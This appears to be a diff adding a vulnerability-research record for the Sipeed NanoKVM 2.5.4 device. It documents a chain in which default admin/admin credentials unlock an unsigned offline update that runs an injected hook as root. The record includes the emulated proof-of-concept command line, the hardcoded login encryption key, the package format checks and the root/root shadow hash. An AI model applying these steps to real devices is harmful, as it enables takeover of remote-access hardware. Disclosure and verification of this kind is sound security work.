@@ -1,0 +1,29 @@
+{
+  "id": "B12-24",
+  "vendor": "Sipeed",
+  "product": "NanoKVM (2.5.4)",
+  "title": "Sipeed NanoKVM 2.5.4 — Unsigned offline application update (admin session, reachable via factory default admin/admin credentials) enables persistent root code execution",
+  "cwe": "CWE-494 (Download of Code Without Integrity Check); CWE-1392 (Use of Default Credentials)",
+  "cvss31": "7.2 CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "confirmed",
+    "arch": "riscv64 (qemu-system-riscv64 -M virt -cpu thead-c906, TCG)",
+    "command": "bash poc/emu/prep.sh && bash poc/emu/build_emu.sh \"$PWD\" && POC_LIBKVM=\"$PWD/_work/ram/libkvm.so\" bash poc/build_poc_package.sh \"$PWD/_work/rootfs\" \"$PWD/_work/pkg\" && bash poc/emu/run_poc_vm.sh 46324 1200 && python3 poc/nanokvm_chain_poc.py --target http://127.0.0.1:46324 --package _work/pkg/nanokvm_9.9.9.tar.gz",
+    "observed": "Factory-state guest: NanoKVM-Server (uid 0, sha256 81685c41...) LISTEN *:80. GET /api/auth/account without session -> HTTP 401 'unauthorized'; wrong password -> code -2; POST /api/auth/login admin / AES-256-CBC('admin', key 'nanokvm-sipeed-2024') -> {\"code\":0,\"msg\":\"success\"} + Set-Cookie nano-kvm-token=<JWT, Max-Age=2678400>; server log '[login.go:65] user logged in: admin'; /api/auth/account -> role admin with permissions incl. terminal, update; /api/auth/password -> {\"isUpdated\":false}. POST /api/application/update/offline with X-SHA256-Checksum of all zeros -> 'sha256 checksum mismatch'; same 16,088,429-byte attacker package with the uploader-computed sha256 91b16e3c... -> {\"code\":0,\"msg\":\"success\"}; in-guest: /kvmapp replaced (old tree in /root/old), /kvmapp/version = 9.9.9, S95nanokvm restart executed the injected hook as uid=0(root) (marker /tmp/poc-update-hook.txt), server restarted as root (pid 748).",
+    "screenshots": [
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "tools/emu/emu_boot_probe.py returns UnsupportedArch (em_243/riscv64); the vendor 5.10 CVI kernel does not boot on QEMU virt, so a generic Debian riscv64 kernel + the firmware's generic musl (bound over the T-Head loader paths) + a no-video stub for libkvm.so were used (Codex recipe in emulation_evidence/). Video, HID, I2C, Wi-Fi and the kvm_system multimedia process do not work in the guest (kvm_system SIGSEGV). Console login root/root returned 'Login incorrect' on the emulated serial console (not resolved); root/root is supported by the offline crypt() match of /etc/shadow and the vendor login-page text only."
+  },
+  "notes": "Corrections to analysis_batch_12/runs/B12-24/report.md: (1) admin/admin was inferred from the login page only; the server-side origin is now located and confirmed dynamically: authn.defaultDatabase (0x3a3cb0, authn/store.go:539) hashes the literal 'admin' (rodata 0x962d55) with bcrypt and authn.(*Store).loadLocked uses it when no account file exists; the default account has role admin with 'update' and 'terminal' permissions. (2) 2.5.4 uses a bcrypt account store (authn package): service/auth.(*Service).Login is at 0x4ea6c8, changeUserPassword at 0x4eb7e0 (not 0x4eb830), restartServices at 0x4e4720 (0x4e4760 is the string load). (3) '/dev/root / ext2 rw,noauto' is /etc/fstab line 2, not 3. (4) The offline update has additional structural checks (package name regex ^nanokvm_[0-9]+\\.[0-9]+\\.[0-9]+\\.tar\\.gz$, top-level directory named like the package, required files server/NanoKVM-Server, kvm_system/kvm_system, system/init.d/S95nanokvm, size and entry-count limits); none authenticates the package, the NO_VERIFY verdict stands. (5) root/root (system) is confirmed statically only: /etc/shadow hash == crypt('root','$5$VLrvc0P0Ij$'), and the guest's /etc/shadow still holds that hash after first boot, but a console login was not achieved in emulation. (6) Emulation artifact: with the stub library bind-mounted (Codex 'auto' recipe) the accepted package failed at backupCurrentApp with 'device or resource busy'; copying the stub into the snapshot fixed it (runs 2-3). Raw evidence: emulation_evidence/poc-chain-transcript.txt, poc-console-run{1,2,3}.log, poc-guest-console-extract.txt, static-verification.txt, poc-*.http."
+}
